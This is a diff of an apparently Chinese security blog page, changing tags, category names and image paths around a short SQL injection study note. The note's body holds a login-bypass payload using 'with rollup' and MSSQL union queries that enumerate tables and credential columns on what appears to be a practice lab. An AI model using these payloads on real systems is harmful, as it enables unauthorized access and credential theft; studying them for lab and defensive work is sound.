@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,Web漏洞,Web漏洞,MSSQL,SQL注入," />
+    <meta name="keywords" content="Web安全,SQL注入," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/Web%E5%AE%89%E5%85%A8/">
+            Web安全
           </a>
       </span>
     
@@ -251,15 +251,15 @@
 
   <div class="article-content">
     <div class="markdown-body">
-      <h3 id="sql注入情况"><a href="#sql注入情况" class="headerlink" title="sql注入情况"></a>sql注入情况</h3><p><img src="/images/notes/034/image-20220525172214000.jpg" alt="image-20220525172214000"></p>
+      <h3 id="sql注入情况"><a href="#sql注入情况" class="headerlink" title="sql注入情况"></a>sql注入情况</h3><p><img src="/images/notes/032/image-20220525172214000.jpg" alt="image-20220525172214000"></p>
 <p>sql语句：在输入用户名进行sql语句，密码则不输入，在上面的源码中，用户输入的密码会与查询出来的结果每一行进行判断比较，</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">payload：</span><br><span class="line">a&#x27;/**/or/**/true/**/group/**/by/**/password/**/with/**/rollup/**/#</span><br></pre></td></tr></table></figure>
 
 <p>关键查询：with rollup</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">with rollup的查询：会在返回结果的最后一行用null返回结果</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/034/image-20220525172214001.png" alt="image-20220525172214001"></p>
-<p><img src="/images/notes/034/image-20220525172214002.png" alt="image-20220525172214002"></p>
+<p><img src="/images/notes/032/image-20220525172214001.png" alt="image-20220525172214001"></p>
+<p><img src="/images/notes/032/image-20220525172214002.png" alt="image-20220525172214002"></p>
 <h3 id="mssql-注入union"><a href="#mssql-注入union" class="headerlink" title="mssql 注入union"></a>mssql 注入union</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">查询test数据库中的表</span><br><span class="line">select 1,(select top 1 name from mozhe_db_v2.dbo.sysobjects where xtype=&#x27;u&#x27;),null,</span><br><span class="line">    </span><br><span class="line"></span><br><span class="line">查询列名</span><br><span class="line">id=-2 union all select null,(select top 1 col_name(object_id(&#x27;manage&#x27;),1) from sysobjects),null,null</span><br><span class="line">也是利用第二显位来做查询</span><br><span class="line"></span><br><span class="line">红色的1代表查询第一列，假设要查询第二列更改为2即可</span><br><span class="line"></span><br><span class="line">依次查询后，发现第二列第三列为username 和 password</span><br></pre></td></tr></table></figure>
 
     </div>
@@ -299,18 +299,6 @@
       <span>
         
           <i class="iconfont icon-06tags"></i>标签: 
-          
-          <span class="span--tag">
-            <a href="/tags/Web%E6%BC%8F%E6%B4%9E/">
-              #Web漏洞
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/MSSQL/">
-              #MSSQL
-            </a>
-          </span>
           
           <span class="span--tag">
             <a href="/tags/SQL%E6%B3%A8%E5%85%A5/">
